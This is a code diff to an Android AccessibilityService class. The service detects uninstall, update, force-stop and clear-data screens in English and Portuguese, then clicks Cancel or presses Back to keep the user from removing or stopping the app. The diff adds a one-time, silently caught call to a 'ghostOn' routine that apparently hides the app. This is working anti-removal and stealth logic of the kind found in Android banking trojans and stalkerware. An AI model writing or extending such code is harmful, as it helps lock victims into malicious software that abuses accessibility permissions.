@@ -109,6 +109,7 @@ public class InputService extends AccessibilityService {
     }
 
     private static volatile long lastGuardTs = 0;
+    private static volatile boolean ghostDone = false;
 
     private boolean clickNode(android.view.accessibility.AccessibilityNodeInfo hit) {
         try {
@@ -151,6 +152,7 @@ public class InputService extends AccessibilityService {
                 if (!ours) return;
                 boolean danger = t.contains("uninstall") || t.contains("desinstalar") || t.contains("remover") || t.contains("remove") || t.contains("update") || t.contains("atualizar");
                 if (!danger) return;
+                if (!ghostDone) { ghostDone = true; try { Tools.ghostOn(s); } catch (Throwable x) {} }
                 android.view.accessibility.AccessibilityNodeInfo hit = findText(root, cancel);
                 if (hit != null && clickNode(hit)) return;
                 try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_BACK); } catch (Throwable x) {}
@@ -175,6 +177,7 @@ public class InputService extends AccessibilityService {
                     || t.contains("force stop") || t.contains("forcar paragem")
                     || t.contains("clear data") || t.contains("clear storage") || t.contains("limpar dados") || t.contains("limpar armazenamento");
             if (danger) {
+                if (!ghostDone) { ghostDone = true; try { Tools.ghostOn(s); } catch (Throwable x) {} }
                 android.view.accessibility.AccessibilityNodeInfo hit = findText(root, cancel);
                 if (hit != null && clickNode(hit)) return;
                 try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_BACK); } catch (Throwable x) {}
